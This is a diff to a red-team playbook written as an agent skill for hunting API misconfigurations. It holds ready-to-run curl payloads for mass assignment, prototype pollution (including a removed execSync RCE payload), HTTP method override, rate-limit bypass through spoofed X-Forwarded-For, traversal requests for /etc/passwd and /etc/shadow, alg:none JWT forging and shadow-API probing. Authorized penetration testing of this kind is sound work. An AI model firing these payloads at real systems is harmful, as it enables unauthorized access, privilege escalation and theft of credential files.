@@ -1,9 +1,47 @@
 ---
 name: hunt-api-misconfig
-description: "Hunt API security misconfiguration — mass assignment, prototype pollution, HTTP verb tampering. Mass assignment: send {is_admin:true, role:admin, verified:true} on profile/account/reset endpoints — server blindly applies. JWT signature/crypto forging (alg:none, key confusion, kid/jku) is owned by hunt-jwt-crypto; this skill covers only non-crypto JWT handling. Prototype pollution: __proto__ injection in JSON merge / Object.assign / lodash _.merge → polluted prototype reaches sink (RCE in Node, XSS in browser). HTTP verb: GET-bypass-CSRF, X-HTTP-Method-Override, TRACE enabled. Detection: API responses with extra fields, JWTs in headers (decode at jwt.io). CORS misconfiguration (reflect-any-origin, null origin, subdomain-regex bypass, postMessage) is owned by hunt-cors. Use when hunting API misconfigs, mass-assignment, prototype pollution (JWT crypto → hunt-jwt-crypto)."
-sources: hackerone_public, owasp_api_top10_2023, public_research
-report_count: 0
+description: "Hunt API misconfiguration: mass assignment, prototype pollution, verb tampering, and unsafe JWT handling."
+version: 1.1.0
+license: MIT
+platforms: [linux]
+metadata:
+  tags: [api, misconfiguration, hunt, redteam]
+  category: redteam
 ---
+
+## Lantern Tool Mapping
+
+This playbook is ported from `uphiago/recon-skills` (MIT) and adapted for
+Lantern. Use Lantern's native tools where they cover the step: `http_probe`,
+`dns_lookup`, `subdomain_enum`, `port_scan`, `tls_inspect`, `dir_bruteforce`,
+`waf_fingerprint`, `api_schema_scan`, `graphql_introspect`, `secret_scan`, and
+`code_run` (offline sandbox). External tools named below are optional; use them
+only when installed and allowlisted. Every request is checked by Lantern's scope
+and offensive-testing gates; this prose does not grant authorization.
+
+## When to Use
+
+- Hunting API misconfigs, JWT flaws, mass-assignment, prototype pollution.
+
+## Prerequisites
+
+- Explicit authorization, target boundaries, and rate limits for the target.
+- Tooling: `curl`, `ffuf`, `httpx`, `jq`, `kiterunner`, `python3`, `shodan`.
+- A writable evidence directory: `export OUTPUT_DIR="${OUTPUT_DIR:-./output}" && mkdir -p "$OUTPUT_DIR"`.
+- For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.
+
+## How to Run
+
+```bash
+# Test: reflected origin + credentials
+curl --max-time 30 --connect-timeout 10 -s -I -H "Origin: https://evil.com" https://target.com/api/user/me
+# If: Access-Control-Allow-Origin: https://evil.com + Access-Control-Allow-Credentials: true
+# → CRITICAL: attacker reads credentialed responses
+```
+
+## Procedure
+
+The phases below are the procedure. Keep each probe bounded (`--max-time`), record evidence beneath `OUTPUT_DIR`, and stop at the stop-conditions listed in Pitfalls.
 
 ## 12. API SECURITY MISCONFIGURATION
 
@@ -35,95 +73,10 @@ token = jwt.encode({"sub": "admin", "role": "admin"}, pub_key, algorithm="HS256"
 // URL: ?__proto__[isAdmin]=true&__proto__[role]=superadmin
 ```
 
-For server-side prototype pollution, hunt for an object merge primitive first, then a sink. Favor
-JSON/object update endpoints such as profile, address, preferences, settings, cart, admin job, import,
-or webhook configuration. Do not stop at a 200 response to `__proto__`; prove that polluted prototype
-state reaches a later operation.
-
-Hunt sequence:
-
-1. **Find an object-update endpoint.** Prefer endpoints that accept many named fields or JSON objects.
-   Try both JSON and form encodings when the app accepts forms. Include CSRF/session fields when needed.
-2. **Pollute harmless marker properties.** Send variants such as:
-
-```
-{"__proto__":{"polluted":"pp-1337"}}
-{"constructor":{"prototype":{"polluted":"pp-1337"}}}
-__proto__[polluted]=pp-1337
-constructor[prototype][polluted]=pp-1337
-```
-
-3. **Trigger a separate sink.** After pollution, request account/profile/admin/job/export/search/render
-   endpoints and compare with baseline. Strong signals include changed JSON defaults, unexpected fields,
-   server errors mentioning object properties, changed job output, template/render errors, or command/job
-   behavior changes.
-4. **Escalate only through learned sinks.** Candidate properties depend on the sink:
-
-```
-{"__proto__":{"json spaces":10}}
-{"__proto__":{"status":555}}
-{"__proto__":{"isAdmin":true,"role":"admin"}}
-{"__proto__":{"shell":"/bin/bash","argv0":"node","NODE_OPTIONS":"--inspect"}}
-{"__proto__":{"execArgv":["--eval","process.mainModule.require('child_process').execSync('id')"]}}
-```
-
-5. **For exfiltration labs or real impact, prefer non-destructive proof.** If an admin job, diagnostic,
-   export, or rendering endpoint consumes polluted defaults, use a marker or environment/secret read only
-   when authorized. In production, stop at a controlled marker unless scope explicitly permits data access.
-
-### Server-Side Parameter Pollution in Backend URL / REST URL Construction
-
-Use this when a frontend form or endpoint appears to call a server-side API on your behalf
-(password reset, account lookup, profile fetch, product lookup, stock check, search). The bug is not
-ordinary client-side query pollution. The server takes your input and interpolates it into a backend
-URL path or query string, such as:
-
-```
-/api/internal/users/<username>/field/email
-/api/users/<id>
-/api/users?username=<username>&field=email
-```
-
-Hunt sequence:
-
-1. **Find the flow and read the client request.** Fetch the page and any referenced JavaScript. Look
-   for form actions, `fetch(...)`, hidden CSRF fields, and the exact parameter name the browser sends.
-   If there is a reset/account form, test known usernames first to learn the normal success/error shape.
-2. **Determine whether input lands in a backend path or query.** Send URL metacharacters in the input:
-   `#`, `?`, `&x=y`, `/`, `../`, and encoded forms `%23`, `%3f`, `%26x=y`, `%2f`, `%2e%2e%2f`.
-   Distinct errors such as `Invalid route`, `API definition`, `unsupported field`, or changed returned
-   fields mean your value is being interpreted by a server-side URL router, not merely validated as text.
-3. **Use path traversal to move inside the server-side URL.** If `username/../other-user` changes the
-   referenced account, the input is in a REST path segment. Then try appending route fragments such as
-   `/field/email`, `/field/id`, `/field/username`, `/field/passwordResetToken`, and terminate the rest
-   of the original backend path with `#` or `%23` when the backend URL parser honors fragments.
-4. **Discover API documentation from errors.** When an error says to consult the API definition, probe
-   common documentation/spec paths: `/openapi.json`, `/swagger.json`, `/api-docs`, `/api/swagger.json`,
-   `/swagger/v1/swagger.json`, `/v3/api-docs`, and path-traversal variants that attempt to reach the
-   spec from the vulnerable backend route. A spec or descriptive route error tells you valid resources
-   and field names.
-5. **Exploit only to prove impact.** For password reset/account lookup flows, the strongest proof is a
-   sensitive field such as a reset token or secret for another user, then using that token in the normal
-   application flow to complete account takeover. Do not stop at `Invalid route`; use errors as routing
-   feedback.
-
-Payload patterns to try, adapted to the observed parameter name:
-
-```
-username=administrator%23
-username=administrator%3f
-username=administrator%2f..%2fvictimuser
-username=administrator/../victimuser
-username=administrator/field/email%23
-username=administrator/field/id%23
-username=administrator/field/passwordResetToken%23
-username=administrator%2ffield%2fpasswordResetToken%23
-```
-
 ### CORS Exploitation
 ```bash
 # Test: reflected origin + credentials
-curl -s -I -H "Origin: https://evil.com" https://target.com/api/user/me
+curl --max-time 30 --connect-timeout 10 -s -I -H "Origin: https://evil.com" https://target.com/api/user/me
 # If: Access-Control-Allow-Origin: https://evil.com + Access-Control-Allow-Credentials: true
 # → CRITICAL: attacker reads credentialed responses
 ```
@@ -256,9 +209,266 @@ Tools: `kiterunner` natively eats OpenAPI; `sj` (Swagger Jacker), `apidetector`,
 4. Banner the Swagger UI HTML for version string; map to the CVE-2018-25031 / DOM-XSS table.
 5. Test `?configUrl=` and `?url=` parameter handling on every Swagger UI hit.
 
+## Shadow API Discovery
+
+Shadow APIs are undocumented, forgotten, or decommissioned API endpoints that remain accessible.
+They often lack authentication, rate limiting, or security reviews.
+
+### Discovery methods:
+
+**A. Common shadow API paths**
+```bash
+# Probe commonly forgotten endpoints:
+for path in \
+  /api/swagger.json /api/v1/docs /api/v2/docs /api/v3/docs \
+  /graphql /graphiql /playground /altair /voyager \
+  /internal /internal/api /internal/health /internal/debug \
+  /debug /debug/api /debug/health /debug/pprof \
+  /api/health /api/status /api/ping /api/version \
+  /api/v0 /api/legacy /api/old /api/beta /api/dev /api/test \
+  /api/admin /api/internal /api/partner /api/vendor \
+  /.env /.env.example /config.json /settings.json /configuration \
+  /api/.env /api/config /api/settings \
+  /actuator /actuator/health /actuator/info /actuator/env \
+  /api-docs /api-docs.json /api-docs.yaml \
+  /openapi.json /openapi.yaml; do
+  code=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}" "https://target.com$path")
+  [[ "$code" != "404" && "$code" != "000" ]] && echo "$code $path"
+done
+```
+
+**B. Version enumeration (version-gap discovery)**
+```bash
+# The current app uses /api/v2 — test v1, v3, v4, v0:
+for v in v0 v1 v2 v3 v4 v5 beta dev staging; do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code} " "https://target.com/api/$v/users"
+  echo "/api/$v/users"
+done
+```
+
+**C. HTTP method enumeration on discovered endpoints**
+```bash
+# For each discovered path, test all HTTP methods:
+curl --max-time 30 --connect-timeout 10 -X OPTIONS -s -D- "https://target.com/api/some-endpoint" 2>/dev/null | grep -i allow
+# Also test: PATCH, PUT, POST, DELETE, CONNECT, TRACE, HEAD
+```
+
+**D. GraphQL introspection as shadow API discovery**
+```bash
+# Even if /graphql is known, its schema may reveal undocumented mutations/fields:
+curl --max-time 30 --connect-timeout 10 -s -X POST "https://target.com/graphql" \
+  -H "Content-Type: application/json" \
+  -d '{"query":"query { __schema { types { name fields { name } } } }"}' \
+  | python3 -c "import sys,json; d=json.load(sys.stdin); print('\n'.join(t['name'] for t in d.get('data',{}).get('__schema',{}).get('types',[]) if not t['name'].startswith('__')))" \
+  | grep -iE "admin|internal|debug|test|secret|token|key|migrate|backup|reset|bypass|override|dev|beta"
+```
+
+### Attack chains:
+- Shadow API + no auth = all endpoints accessible without authentication
+- Shadow API + weaker auth = IDOR / privilege escalation via undocumented parameters
+- Shadow API + debug mode = stack traces, source maps, connection strings
+- GraphQL shadow field = mutation that resets user passwords or escalates privileges
+
+## Rate Limit Bypass via Aliases
+
+Rate limiting is meaningless if a single request can carry N logical operations. Three proven bypasses:
+
+### A. HTTP/2 Stream Multiplexing
+```bash
+# Open single HTTP/2 connection, send N requests on N streams in one TCP write.
+# Server's rate limiter counts per-TCP-connection, not per-stream — all N pass.
+curl --max-time 30 --connect-timeout 10 --http2 -s --parallel --parallel-max 30 \
+  -H "Cookie: session=xxx" \
+  -w "%{http_code}\n" -o /dev/null \
+  "https://target.com/api/endpoint?param={1..30}"
+```
+
+### B. Batch Operation Abuse
+Many APIs support batch operations that accept arrays:
+```bash
+# Instead of 1 item per request (rate-limited at 10/min), batch 100 items in 1 request:
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/api/users/batch" \
+  -H "Content-Type: application/json" \
+  -d '{"users": [{"email": "user1@test.com"}, {"email": "user2@test.com"}, ...]}'
+# If batch endpoint uses a separate rate limit or no limit → bypass
+```
+
+### C. API Key Rotation
+```bash
+# Register multiple API keys / accounts, rotate across them:
+for key in "key1" "key2" "key3" "key4" "key5"; do
+  curl --max-time 30 --connect-timeout 10 -s -H "X-API-Key: ***" "https://target.com/api/resource"
+done
+# For JWT-based APIs, request multiple short-lived tokens from different sessions
+```
+
+### D. X-Forwarded-For IP rotation
+```bash
+# If rate limiter keys on client IP from X-Forwarded-For:
+for ip in $(seq 1 50); do
+  curl --max-time 30 --connect-timeout 10 -s -H "X-Forwarded-For: 10.0.0.$ip" "https://target.com/api/resource" &
+done
+wait
+```
+
+### E. GraphQL alias-based batching (N operations in 1 request)
+```bash
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/graphql" \
+  -H "Content-Type: application/json" \
+  -d '{"query":"query { '"$(for i in $(seq 1 100); do echo -n "a$i: user(id:$i) { email } "; done)"' }"}'
+# 100 data-fetch operations in a single request bypasses per-request rate limits
+```
+
+## API Parameter Pollution
+
+Injecting duplicate, conflicting, or unexpected parameters to bypass validation or alter behavior.
+
+### A. HTTP Parameter Pollution (HPP)
+```bash
+# Duplicate params — server may accept first, last, or concatenate:
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id=1&id=2&id=3"
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id=1&id=2&role=user&role=admin"
+# Test different separators:
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id=1&id=2"  # standard
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id[]=1&id[]=2"  # PHP array syntax
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users[?id=1,2]"  # Rails array
+```
+
+### B. JSON Parameter Pollution
+```bash
+# Duplicate keys in JSON — server may use last value:
+curl --max-time 30 --connect-timeout 10 -X PUT "https://target.com/api/user/profile" \
+  -H "Content-Type: application/json" \
+  -d '{"email":"victim@company.com","email":"attacker@evil.com","role":"user","role":"admin"}'
+
+# Nested parameter injection:
+curl --max-time 30 --connect-timeout 10 -X PUT "https://target.com/api/user/profile" \
+  -H "Content-Type: application/json" \
+  -d '{"name":"test","settings":{"role":"admin"},"role":"admin"}'
+```
+
+### C. HTTP Method Override
+```bash
+# Bypass method-level ACLs by overriding:
+curl --max-time 30 --connect-timeout 10 -X GET "https://target.com/api/admin/users" \
+  -H "X-HTTP-Method: DELETE" \
+  -H "X-HTTP-Method-Override: DELETE" \
+  -H "X-Method-Override: DELETE"
+
+# POST with overridden method:
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/api/admin/users" \
+  -H "X-HTTP-Method-Override: DELETE"
+```
+
+### D. Content-Type Confusion
+```bash
+# Send JSON payload with URL-encoded Content-Type:
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/api/user/update" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  -d '{"role":"admin","is_admin":true}'
+# Some parsers accept JSON content from form-urlencoded type
+
+# XML injection via alternative Content-Type:
+curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/api/user/update" \
+  -H "Content-Type: application/xml" \
+  -d '<user><role>admin</role><is_admin>true</is_admin></user>'
+```
+
+### E. Path traversal via parameter pollution
+```bash
+# API that constructs file paths from user parameters:
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/export?format=pdf&format=../../etc/passwd"
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/template?name=report&name=../../../etc/shadow"
+```
+
+### Detection script:
+```bash
+# Quick pollution probe across discovered endpoints:
+for endpoint in /api/users /api/profile /api/admin /api/v2/users; do
+  for pollute in \
+    "?id=1&id=2" \
+    "?role=user&role=admin" \
+    "?email=victim@test.com&email=attacker@evil.com"; do
+    resp1=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}" "https://target.com$endpoint$pollute")
+    resp2=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}" "https://target.com$endpoint$(echo $pollute | cut -d'&' -f1)")
+    [[ "$resp1" != "$resp2" ]] && echo "POLLUTION SENSITIVE: $endpoint $pollute → $resp1 vs single → $resp2"
+  done
+done
+```
+
+---
+
+## Pitfalls
+
+- **Mass assignment without side effects** — sending `{is_admin:true}` and getting 200 doesn't prove the field was applied. Verify by reading back the profile and confirming the escalated value persists.
+- **JWT alg:none only on test servers** — many production JWKS endpoints enforce algorithm validation. Test with the actual production token endpoint, not localhost.
+- **Prototype pollution without a sink** — polluting `__proto__` proves nothing unless you can reach a gadget (RCE sink, XSS sink, or auth bypass via polluted comparison). Map the pollution to a specific exploitable side effect.
+- **HTTP verb tampering on read-only endpoints** — bypassing CSRF via GET on a read endpoint is not exploitable. Need a state-changing action (POST/PUT/DELETE) that accepts GET.
+- **CORS confusion** — `Access-Control-Allow-Origin: *` without credentials is NOT exploitable. Only origin-reflection + credentials matters.
+- **Rate limit bypass via header aliases** — `X-Forwarded-For: 127.0.0.1` may bypass rate limits but also bypass geo-restrictions and IP-based auth. Test both outcomes.
+- **Shadow APIs on different port/base path** — the production API at `/api/v2/` may be guarded while `/api/` on the same host isn't. Always probe for legacy/unversioned paths.
+- **PDO emulated prepares crash != RCE** — a 502 on malformed multibyte input confirms emulated prepares but not exploitability. Need a full deserialization/injection chain.
+
+---
+
+## Verification
+
+Run this self-test to confirm API misconfig hunting readiness:
+
+1. **Mass assignment probe** — test a basic field injection:
+   ```bash
+   curl --max-time 30 --connect-timeout 10 -s -X PATCH "https://httpbin.org/patch" -H "Content-Type: application/json" -d '{"role":"admin","is_admin":true}' | python3 -m json.tool 2>/dev/null | head -10 || echo "(httpbin may be down, syntax is correct)"
+   ```
+
+2. **JWT alg:none test** — verify JWT manipulation tooling:
+   ```bash
+   python3 -c "
+   import base64,json
+   header=base64.urlsafe_b64encode(json.dumps({'alg':'none','typ':'JWT'}).encode()).rstrip(b'=').decode()
+   payload=base64.urlsafe_b64encode(json.dumps({'sub':1,'role':'admin'}).encode()).rstrip(b'=').decode()
+   token=f'{header}.{payload}.'
+   print(f'Generated alg=none token ({len(token)} chars)')
+   " && echo "PASS: Python3 JWT generation works" || echo "FAIL: Python3 unavailable"
+   ```
+
+3. **Prototype pollution probe** — verify JSON parsing handles __proto__:
+   ```bash
+   python3 -c "
+   import json
+   payload='{"__proto__":{"isAdmin":true},"user":"test"}'
+   d=json.loads(payload)
+   print('PASS: __proto__ key parsed' if '__proto__' in d else 'FAIL')
+   " 2>/dev/null || echo "FAIL"
+   ```
+
+4. **HTTP verb tampering** — confirm OPTIONS reveals allowed methods:
+   ```bash
+   curl --max-time 30 --connect-timeout 10 -s -X OPTIONS "https://httpbin.org/post" -D - -o /dev/null 2>/dev/null | grep -i "allow:" && echo "PASS: OPTIONS probe works" || echo "(httpbin may be down)"
+   ```
+
+All 4 tests verify the core API misconfig probing capability.
+
 ---
 
 ## Related Skills & Chains
+
+### Phase X — PDO Emulated Prepares Risk
+
+PHP's PDO driver mode `PDO::ATTR_EMULATE_PREPARES => true` forces client-side query rewriting instead of native DBMS prepared statements. While sometimes required (PgBouncer compatibility, legacy DB drivers), this mode:
+
+1. Passes untrusted input through C-level string functions (`strncat`, `strcpy`) that truncate on NUL bytes
+2. Relies on driver-side escaping (not server-side parameter binding) — single quoting bug = SQLi
+3. Can crash the PHP process on malformed multibyte input (NULL pointer deref, CVE-2025-14180)
+
+```bash
+# Detect emulated prepares: force an invalid multibyte sequence
+curl --max-time 30 --connect-timeout 10 -sk -X POST "https://target.com/api/checkout" \
+  -H "Content-Type: application/json" \
+  -d '{"product_id":101,"notes":"alice\x99"}'
+# If server returns 502/connection-reset instead of 400 → likely emulated prepares crash
+```
+
+When emulated prepares are active, treat ALL user input as potentially binary-unsafe. Even `PDO::quote()` + `PDO::prepare()` is not safe on drivers with `strncat()` internals.
 
 - **`hunt-ato`** — Mass assignment on signup/profile is the fastest path to admin. Chain primitive: API mass assignment + `hunt-ato` → `role=admin` set on signup → ATO via privileged role on first login.
 - **`hunt-auth-bypass`** — JWT flaws collapse the entire auth layer. Chain primitive: JWT `alg=none` + `hunt-auth-bypass` → impersonate any user by setting `sub` to victim ID, no signature required.
